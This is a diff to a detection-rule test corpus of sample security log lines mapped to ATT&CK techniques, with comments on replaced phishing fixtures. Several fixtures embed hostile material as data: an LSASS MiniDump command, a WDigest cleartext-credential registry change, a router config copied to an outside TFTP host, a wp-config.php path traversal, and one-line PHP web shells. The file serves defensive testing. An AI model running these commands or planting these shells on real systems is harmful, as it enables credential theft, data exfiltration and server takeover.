@@ -1112,7 +1112,12 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1021", desc: "Cloud instance opening a session into the corporate network", line: "<134>Aug 23 11:40:00 aws-vpcflow flowlogs: EC2 i-0a1b2c3d session to on-prem corporate 10.20.30.40:445 over Direct Connect — first time for this instance, unexpected" },
   { technique: "T1021", desc: "Azure Arc running a command on an on-premises server", line: "<134>Aug 23 11:41:00 azure-activity azure: Azure Arc Run Command invoked script on hybrid server fs01.acme.internal, on-prem, initiated by svc-automation" },
   { technique: "T1204.002", desc: "QakBot loader identified on a workstation", line: "<134>Aug 23 11:45:00 ws-4471 edr: Qakbot loader identified, campaign obama270, C2 check-in to 10.9.9.9:443" },
-  { technique: "T1566.001", desc: "Email thread hijacking delivering a payload", line: "<134>Aug 23 11:46:00 mail-gw proofpoint: email thread hijacking detected — replied-to thread carries a password-protected attachment payload" },
+  // REPLACED: this line used to read `proofpoint: email thread hijacking detected —
+  // replied-to thread carries a password-protected attachment payload`, which is not
+  // a record Proofpoint writes. It was written to the RULE's prose, so the corpus had
+  // been proving a rule against its own wording; when the rule moved onto the subject
+  // line and the authentication result, the fixture stopped matching and said so.
+  { technique: "T1566.001", desc: "Email thread hijacking delivering a password-protected attachment", line: "<134>Aug 23 11:46:00 mail-gw proofpoint: dispositions threat_type=phish subject=\"RE: PO 88213 — revised\" sender=accounts@supplier-example.net rcpt=ap@corp.example spf=fail dkim=fail dmarc=fail attachment=\"PO88213.zip\" action=quarantine" },
   { technique: "T0855", desc: "Turbine curtailment command from an unapproved source", line: "<134>Aug 23 11:50:00 wf-ids01 nozomi: IEC 61400-25 WTUR ctlVal write to turbine T-41 from 10.9.9.9 — unauthorised client" },
   { technique: "T0855", desc: "Wind farm SCADA yaw command outside the approved set", line: "<134>Aug 23 11:51:00 wf-ids01 claroty: turbine yaw setpoint command issued from 10.9.9.9 — unauthorised, not in the approved operator list" },
   { technique: "T1190", desc: "Exploit attempt against a host missing the patch", line: "<134>Aug 23 11:55:00 ips01 snort: signature hit CVE-2023-34362 exploit attempt against web01 — host vulnerable, missing patch KB5028166" },
@@ -1427,7 +1432,10 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1486", desc: "Defender names the COLDDRAW encryptor on a file server", line: "<134>Aug 28 14:16:00 fs01 defender: COLDDRAW encryptor detected on host FS01, action quarantine" },
   { technique: "T1055.012", desc: "Cobalt Strike's msagent named pipe created by rundll32", line: "<134>Aug 28 14:20:00 wks41 sysmon: PipeName: \\msagent_4f2b created by rundll32.exe \u2014 beacon named pipe" },
   { technique: "T1555.003", desc: "Browser credentials and a wallet archived and posted to a file drop", line: "<134>Aug 28 14:25:00 wks41 edr: browser credentials and crypto wallet files archived to stage.zip and uploaded to gofile.io by asyncclient.exe" },
-  { technique: "T1566.001", desc: "Reply-chain thread hijacking delivers an attachment to 41 recipients", line: "<134>Aug 28 14:26:00 mail01 proofpoint: email thread hijacking campaign \u2014 reply-chain attachment delivered malware to 41 recipients" },
+  // REPLACED for the same reason, and the old line also asserted a COUNT ("41
+  // recipients") that a per-message gateway record does not carry — a fan-out is a
+  // threshold rule's job, not a pattern's.
+  { technique: "T1566.001", desc: "Reply-chain thread hijacking delivering malware, as the gateway records one message of it", line: "<134>Aug 28 14:26:00 mail01 proofpoint: dispositions threat_type=phish subject=\"RE: Updated remittance advice\" sender=finance@partner-example.net rcpt=payroll@corp.example spf=fail dmarc=fail attachment=\"remittance.html\" action=quarantine" },
 
   // ── 2.1184.0 — the compliance-framework layer ──────────────────────────
   // A rule named for a regulation describes a legal CONSEQUENCE, not an event.
@@ -2126,4 +2134,87 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1048", desc: "…and Mimecast holding it", line: "<13>Oct  3 09:01:00 mim1 mimecast: DLP policy=\"Credit Card\" action=hold sender=jdoe@corp.example recipient=buyer@vendor.example messageId=<abc@corp> route=outbound" },
   // And the control being UNDONE, which nothing in the library owned.
   { technique: "T1048", desc: "An administrator overriding the DLP block, which was reported as a Slack channel share", line: "{\"Operation\":\"DlpRuleUndo\",\"Workload\":\"Exchange\",\"UserId\":\"admin@corp.example\",\"PolicyDetails\":[{\"PolicyName\":\"PCI DSS\",\"Rules\":[{\"RuleName\":\"Credit Card Number\",\"Actions\":[\"Override\"]}]}]}" },
+
+  // A person telling their identity provider the prompt was not theirs. Somebody has
+  // the password and is standing at the second factor. Duo's record was read; the two
+  // providers a small business is likelier to have reached nothing.
+  { technique: "T1621", desc: "Duo's fraud button, which was the only one of these the library could read", line: "{\"event_type\":\"authentication\",\"result\":\"fraud\",\"reason\":\"user_marked_fraud\",\"factor\":\"duo_push\",\"username\":\"jdoe\",\"access_device\":{\"ip\":\"203.0.113.9\"},\"application\":{\"name\":\"Microsoft 365\"},\"integration\":\"Microsoft 365\"}" },
+  { technique: "T1621", desc: "…and Okta stating the sign-in came from a PHISHING SITE, which raised nothing anywhere", line: "{\"eventType\":\"user.authentication.auth_via_mfa\",\"outcome\":{\"result\":\"FAILURE\",\"reason\":\"FastPass declined phishing attempt\"},\"actor\":{\"alternateId\":\"jdoe@corp.example\"},\"client\":{\"ipAddress\":\"203.0.113.9\"}}" },
+  { technique: "T1621", desc: "…and Entra's fraud alert, in the variant where nobody acted on it", line: "{\"category\":\"AuditLogs\",\"properties\":{\"activityDisplayName\":\"Fraud reported - no action taken\",\"initiatedBy\":{\"user\":{\"userPrincipalName\":\"jdoe@corp.example\"}},\"result\":\"success\"}}" },
+
+  // The server writing a card table to a file on disk — the plainest exfiltration
+  // record postgres emits, and the one all three card rules were missing.
+  { technique: "T1213", desc: "A postgres COPY of card numbers to a file, which only a generic PII rule had read", line: "<13>Oct  3 12:01:00 db1 postgres[2212]: duration: 4211.882 ms  statement: COPY (SELECT card_number, cvv_encrypted FROM payments) TO '/tmp/out.csv' WITH CSV" },
+  { technique: "T1213", desc: "…and a pgaudit SELECT of twenty thousand rows from a cardholder table, which needed the parser to keep the table name", line: "<13>Oct  3 12:00:00 db1 postgres[2211]: user=jdoe,db=shop LOG:  AUDIT: SESSION,14,1,READ,SELECT,TABLE,public.cardholder_data,\"SELECT pan, exp_month, exp_year, cardholder_name FROM cardholder_data LIMIT 20000\",<none>" },
+
+  // Somebody being made an administrator in a business application — five records,
+  // five platforms, and before this release not one of them reached ANY rule. For a
+  // business that runs on SaaS this is the privilege escalation that matters.
+  { technique: "T1098.003", desc: "Confluence granting a site-wide administrator permission", line: "{\"type\":\"page_viewed\",\"attributes\":{\"action\":\"admin_permission_granted\",\"actionDetails\":[{\"name\":\"permission\",\"values\":[\"SYSTEM_ADMIN\"]}],\"actor\":{\"email\":\"jdoe@corp.example\"},\"context\":[{\"type\":\"GLOBAL\"}]},\"product\":\"confluence\"}" },
+  { technique: "T1098.003", desc: "…and Jira's own audit spelling of the same grant", line: "<13>Oct  8 09:04:00 atl1 atlassian-audit: action=\"User granted global permission\" category=\"Permissions\" actor=jdoe@corp.example object=\"System Administrator\" product=jira changedValues=\"[] -> [SYSTEM_ADMIN]\"" },
+  { technique: "T1098.003", desc: "…and a helpdesk user promoted to Administrator, where the customer data lives", line: "{\"url\":\"/api/v2/users/4471\",\"action\":\"update\",\"actor_name\":\"jdoe\",\"change_description\":\"Role changed from End user to Administrator\",\"source_type\":\"user\",\"source_label\":\"bnorm\",\"zendesk\":true}" },
+  { technique: "T1098.003", desc: "…and a GitHub organisation member made an admin", line: "{\"action\":\"org.update_member\",\"actor\":\"jdoe\",\"user\":\"bnorm\",\"permission\":\"admin\",\"org\":\"corp\",\"created_at\":\"2026-10-08T09:06:00Z\",\"actor_ip\":\"203.0.113.9\"}" },
+  { technique: "T1098.003", desc: "…and a GitLab group access level raised from Developer to Owner", line: "<13>Oct  8 09:07:00 git1 gitlab: audit action=\"change_access_level\" author=jdoe target=bnorm from=Developer to=Owner entity_type=Group entity=corp ip=203.0.113.9" },
+  // And a remote-access authentication SUCCEEDING from an anonymiser, which means
+  // somebody is inside with valid credentials.
+  { technique: "T1133", desc: "An Okta session opened from a Tor exit relay, by the provider's own verdict", line: "{\"eventType\":\"user.session.start\",\"outcome\":{\"result\":\"SUCCESS\"},\"actor\":{\"alternateId\":\"jdoe@corp.example\"},\"client\":{\"ipAddress\":\"185.220.101.45\",\"geographicalContext\":{\"country\":\"Romania\",\"city\":\"Bucharest\"}},\"securityContext\":{\"isProxy\":true,\"asOrg\":\"Tor Exit Relay\"}}" },
+
+  // The network's own blueprint leaving the building, and the website being taken
+  // apart. Both reached nothing, or only a rule that could not name the fix.
+  { technique: "T1602.002", desc: "A router config copied to an external TFTP server — SNMP strings, VPN keys and ACLs in one line", line: "<13>Oct  6 09:04:00 rtr1 1235: %SYS-6-CFG_COPY: copy running-config tftp://203.0.113.9/rtr1-config by admin from vty0 (10.0.0.31)" },
+  { technique: "T1190", desc: "A WordPress file-manager plugin reached with a cmd parameter by a scripted client", line: "<13>Oct  6 09:05:00 web1 nginx: 203.0.113.9 - - [06/Oct/2026:09:05:00 +0000] \"GET /wp-content/plugins/file-manager/lib/php/connector.minimal.php?cmd=upload HTTP/1.1\" 200 1842 \"-\" \"python-requests/2.31\"" },
+  { technique: "T1190", desc: "…and the admin-ajax action endpoint walked back to wp-config.php", line: "<13>Oct  6 09:06:00 web1 nginx: 203.0.113.9 - - [06/Oct/2026:09:06:00 +0000] \"POST /wp-admin/admin-ajax.php?action=duplicator_download&file=../../../../wp-config.php HTTP/1.1\" 200 4211 \"-\" \"curl/8.4\"" },
+  // The two volumetric rules, whose patterns had demanded the conclusion the
+  // threshold exists to compute. One record each is what the counter needs many of.
+  { technique: "T1048", desc: "One upload to an external host, which is what a hundred of makes an exfiltration", line: "<13>Oct  6 09:01:00 proxy1 zscaler: user=jdoe@corp.example action=Allowed url=\"https://files.example/upload\" method=POST reqsize=2097152 respsize=512 urlcategory=\"File Hosting\" dstip=198.51.100.44" },
+  { technique: "T1039", desc: "…and one file read off a share, which is what a hundred of makes a mass copy", line: "<13>Oct  6 09:02:00 fs1 audit: type=PATH msg=audit(1759740120.4:881): item=0 name=\"/srv/share/customers/row_0441.pdf\" nametype=NORMAL uid=1001 auid=1001 comm=\"smbd\"" },
+
+  // The phishing-delivery family, probed against nine real mail-gateway records. The
+  // reply-chain attack and the SVG attachment both reached only generic rules, and
+  // the scanner's open-relay verdict reached nothing at all.
+  { technique: "T1566.001", desc: "A reply-chain phish: the subject claims a thread the recipient is in, and the sender cannot prove who it is", line: "<13>Oct  5 09:00:00 mail1 proofpoint: dispositions threat_type=phish subject=\"RE: Invoice 4471 payment\" sender=supplier@vendor-example.net rcpt=ap@corp.example spf=fail dkim=fail dmarc=fail msgid=<abc@vendor> action=quarantine" },
+  { technique: "T1566.001", desc: "…and the nastier one, where the From is a real internal address arriving from outside with an SVG attached", line: "<13>Oct  5 09:01:00 mim1 mimecast: Email received subject=\"RE: Q3 contract review\" sender=jdoe@corp.example senderIp=203.0.113.9 rcpt=cfo@corp.example spf=fail dkim=none dmarc=fail attachment=\"scan.svg\" size=41200 route=inbound" },
+  { technique: "T1190", desc: "A scanner's open-relay verdict — the only log line that states a relay is open", line: "<13>Oct  5 09:05:00 scan1 nessus: plugin_id=11832 plugin_name=\"SMTP Server Open Relay\" host=10.0.0.25 port=25/tcp severity=high result=\"The remote SMTP server is an open relay\"" },
+
+  // The Windows credential-theft and defence-evasion path, which is what a real
+  // small-business ransomware incident is made of. Six criticals sat UNTESTED here —
+  // no corpus line had ever reached them — and two were broken in ways only a real
+  // record shows.
+  { technique: "T1003.001", desc: "LSASS dumped with the signed DLL that ships with Windows, in Sysmon's shape", line: "<13>Oct  4 10:00:00 WS07 Sysmon: Process Create: CommandLine: rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 712 C:\\Users\\Public\\out.dmp full Image: C:\\Windows\\System32\\rundll32.exe ParentImage: C:\\Windows\\System32\\cmd.exe User: CORP\\jdoe" },
+  { technique: "T1003.001", desc: "…and the same command as the Windows Security log records it", line: "{\"EventID\":4688,\"Provider\":\"Microsoft-Windows-Security-Auditing\",\"NewProcessName\":\"C:\\\\Windows\\\\System32\\\\rundll32.exe\",\"CommandLine\":\"rundll32 comsvcs.dll MiniDump 712 c:\\\\t.dmp full\",\"SubjectUserName\":\"jdoe\",\"Computer\":\"WS07\"}" },
+  { technique: "T1112", desc: "Cleartext passwords put back into LSASS memory — the registry write, with the value that matters", line: "<13>Oct  4 10:02:00 WS07 Sysmon: Registry value set: TargetObject: HKLM\\SYSTEM\\CurrentControlSet\\Control\\SecurityProviders\\WDigest\\UseLogonCredential Details: DWORD (0x00000001) Image: C:\\Windows\\System32\\reg.exe User: CORP\\jdoe" },
+  { technique: "T1112", desc: "…and the same change made with reg.exe on the command line", line: "<13>Oct  4 10:03:00 WS07 Sysmon: Process Create: CommandLine: reg add HKLM\\SYSTEM\\CurrentControlSet\\Control\\SecurityProviders\\WDigest /v UseLogonCredential /t REG_DWORD /d 1 /f Image: C:\\Windows\\System32\\reg.exe User: CORP\\jdoe" },
+  { technique: "T1562.009", desc: "Safe Mode with NETWORKING — the variant a crew uses, because it still reaches the file shares", line: "<13>Oct  4 10:04:00 WS07 Sysmon: Process Create: CommandLine: bcdedit /set {default} safeboot network Image: C:\\Windows\\System32\\bcdedit.exe User: CORP\\Administrator" },
+  { technique: "T1562.009", desc: "…and the minimal variant, which was the only one the rule had ever read", line: "<13>Oct  4 10:21:00 WS07 Sysmon: Process Create: CommandLine: bcdedit /set {default} safeboot minimal Image: C:\\Windows\\System32\\bcdedit.exe User: CORP\\Administrator" },
+
+  // A private key where it should not be, from both directions — the application log
+  // that printed it, and the scanner that found it in a commit.
+  { technique: "T1552.001", desc: "A PEM private key printed into an application log", line: "<13>Oct  4 10:05:00 app1 nodejs: config loaded: tls_key=-----BEGIN RSA PRIVATE KEY-----MIIEogIBAAKCAQEA3Zx... user=svc_app env=prod" },
+  { technique: "T1552.001", desc: "…and gitleaks finding one committed to a repository", line: "<13>Oct  4 10:20:00 ci1 gitleaks: finding rule=\"private-key\" file=deploy/id_rsa commit=9f3c1b2d repo=corp/payments author=jdoe secret=-----BEGIN RSA PRIVATE KEY-----" },
+
+  // Destroying the evidence, and destroying the environment.
+  { technique: "T1562.008", desc: "Azure diagnostic settings deleted off a Key Vault — the logs stop at the source", line: "{\"operationName\":\"MICROSOFT.INSIGHTS/DIAGNOSTICSETTINGS/DELETE\",\"resultType\":\"Success\",\"callerIpAddress\":\"203.0.113.9\",\"identity\":{\"claims\":{\"name\":\"jdoe@corp.example\"}},\"resourceId\":\"/SUBSCRIPTIONS/abc/RESOURCEGROUPS/prod/PROVIDERS/MICROSOFT.KEYVAULT/VAULTS/kv-prod\",\"category\":\"Administrative\"}" },
+  { technique: "T1485", desc: "…and a production Kubernetes namespace deleted, which takes everything in it", line: "{\"kind\":\"Event\",\"verb\":\"delete\",\"user\":{\"username\":\"jdoe\"},\"objectRef\":{\"resource\":\"namespaces\",\"name\":\"prod\"},\"responseStatus\":{\"code\":200},\"sourceIPs\":[\"10.0.0.31\"]}" },
+
+  // Somebody copying the traffic. Four records, four different sensors, and before
+  // this release every one of them reached NOTHING: the mirror half of the tap rule
+  // was asking the switch to call its own configuration unauthorised, and the sniffer
+  // rule described a capture by its side effects instead of its command line.
+  { technique: "T1040", desc: "A switch port mirrored to another port — the record a SPAN session actually writes", line: "<13>Oct  4 09:03:00 sw1 %SPANSESSION-5-CONFIGURED: monitor session 1 source interface Gi1/0/1 both destination interface Gi1/0/24 configured by admin from 10.0.0.31" },
+  { technique: "T1040", desc: "…and ERSPAN, which sends the copy to an address off the box entirely", line: "<13>Oct  4 09:14:00 sw2 config: erspan-id 101 source interface Gi1/0/5 destination ip 10.0.0.99 by netadmin" },
+  { technique: "T1040", desc: "…and a plain tcpdump writing a capture file, in auditd's own EXECVE shape", line: "<13>Oct  4 09:04:00 srv1 audit: type=EXECVE msg=audit(1759700300.1:471): argc=6 a0=\"tcpdump\" a1=\"-i\" a2=\"eth0\" a3=\"-w\" a4=\"/tmp/cap.pcap\" a5=\"port 443\"" },
+  { technique: "T1040", desc: "…and pktmon, which ships with Windows so an attacker need not bring a sniffer", line: "<13>Oct  4 09:12:00 WS07 Sysmon: Process Create: CommandLine: pktmon start --etw -f C:\\Users\\Public\\trace.etl Image: C:\\Windows\\System32\\pktmon.exe User: CORP\\jdoe" },
+
+  // The SMBv3 compression bug, from the two sensors a small business would have. The
+  // rule named for it read neither: it needed the product to print the researcher's
+  // nickname for the bug.
+  { technique: "T1210", desc: "An IDS naming the CVE on an SMBv3 compression RCE attempt", line: "<13>Oct  4 09:00:00 ids1 suricata: [1:2029593:2] ET EXPLOIT SMBv3 Compression Transform Header RCE Attempt (CVE-2020-0796) [Classification: Attempted Administrator Privilege Gain] [Priority: 1] {TCP} 203.0.113.9:51222 -> 10.0.0.20:445" },
+  { technique: "T1210", desc: "…and Defender quarantining the sample, on a file with an ordinary name", line: "{\"EventID\":1116,\"Provider\":\"Microsoft-Windows-Windows Defender\",\"ThreatName\":\"Exploit:Win32/CVE-2020-0796.A\",\"Severity\":\"Severe\",\"Action\":\"Quarantine\",\"Path\":\"C:\\\\Users\\\\jdoe\\\\Downloads\\\\invoice.exe\",\"User\":\"CORP\\\\jdoe\"}" },
+  // And the kit rule's own subject, which it must keep.
+  { technique: "T1189", desc: "An actual exploit-kit landing page, which is what the kit rule is for", line: "<13>Oct  4 09:20:00 ids1 suricata: [1:2027758:3] ET EXPLOIT_KIT Fallout EK Landing Page Dec 02 2018 M1 [Classification: Exploit Kit Activity] [Priority: 1] {TCP} 10.0.0.31:51000 -> 203.0.113.50:80" },
+
+  // The SOURCE of a web shell, read off a file a server was serving. A critical rule
+  // that no corpus line had ever reached.
+  { technique: "T1505.003", desc: "A file-integrity monitor reading PHP that executes request input", line: "<13>Oct  3 13:00:00 web1 ossec: File modified: '/var/www/html/wp-content/uploads/2026/10/thumb.php' content: <?php @eval($_POST['cmd']); ?>" },
+  { technique: "T1505.003", desc: "…and a code scanner naming shell_exec on request input in a served file", line: "<13>Oct  3 13:01:00 web1 clamav-scan: /var/www/html/includes/cfg.php: PHP.Webshell FOUND — shell_exec($_REQUEST['c'])" },
 ];
